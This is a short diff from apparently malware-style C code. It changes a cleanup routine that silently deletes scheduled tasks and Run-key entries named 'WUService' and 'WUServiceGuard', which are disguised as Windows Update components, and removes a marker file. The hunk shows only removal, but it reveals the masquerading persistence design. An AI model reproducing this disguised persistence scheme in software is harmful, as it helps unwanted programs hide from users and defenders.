@@ -405,7 +405,7 @@ void entry() {
 }
 
 static void _unpersist() {
-    WCHAR cl[] = L"cmd.exe /c schtasks /Delete /F /TN \"\\Microsoft\\Windows\\WUService\" >nul 2>&1 & reg delete \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v WUService /f >nul 2>&1 & reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v WUService /f >nul 2>&1";
+    WCHAR cl[] = L"cmd.exe /c schtasks /Delete /F /TN \"\\Microsoft\\Windows\\WUService\" >nul 2>&1 & schtasks /Delete /F /TN \"\\Microsoft\\Windows\\WUServiceGuard\" >nul 2>&1 & reg delete \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v WUService /f >nul 2>&1 & reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v WUService /f >nul 2>&1 & del /f /q \"%ProgramData%\\WUService\\.done\" >nul 2>&1";
     STARTUPINFOW si = { sizeof(si) };
     PROCESS_INFORMATION pi;
     if (CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) {
